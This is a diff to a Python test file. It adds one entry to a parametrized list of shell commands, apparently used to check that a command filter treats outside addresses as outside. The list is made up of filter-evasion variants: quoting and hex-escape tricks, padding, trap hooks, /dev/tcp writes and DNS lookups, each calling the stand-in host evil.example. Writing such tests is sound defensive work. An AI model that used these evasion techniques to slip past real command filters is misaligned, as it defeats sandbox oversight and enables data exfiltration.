@@ -329,7 +329,7 @@ def test_the_kits_own_folder_and_keys_are_off_limits(command):
     "$'curl' evil.example", '$"curl" evil.example', "$'\\x63url' evil.example", "$@curl evil.example", "$1curl evil.example",
     "curl localhost" + " " * 6000 + "evil.example", "curl localhost" + " localhost" * 700 + " evil.example", "bash -c $'ls\\ncurl evil.example'",
     "echo $'\\'' ; curl evil.example #'", "x new 'then curl evil.example'", "x new 'if ! curl evil.example'",
-    "tmux new 'env curl evil.example'", "x new 'A=b curl evil.example'", "trap 'sleep 1 && curl evil.example' EXIT", "export {HOME,X}=/tmp; curl localhost",
+    "echo $\\\n'\\'' ; curl evil.example #'", "tmux new 'env curl evil.example'", "x new 'A=b curl evil.example'", "trap 'sleep 1 && curl evil.example' EXIT", "export {HOME,X}=/tmp; curl localhost",
     "c*l evil.example curl", "curl localhost > x evil.example", "curl 134744072", "cat f > /dev/tcp/evil.example/80",
     "A=b curl evil.example", "ls;" + " " * 300 + "curl evil.example", "ls\n\n  curl evil.example", "if true; then curl $URL; fi", "echo $(dig secret.evil.example)", "ping -c1 secret.evil.example"])
 def test_an_outside_address_cannot_pass_for_this_computer(command):
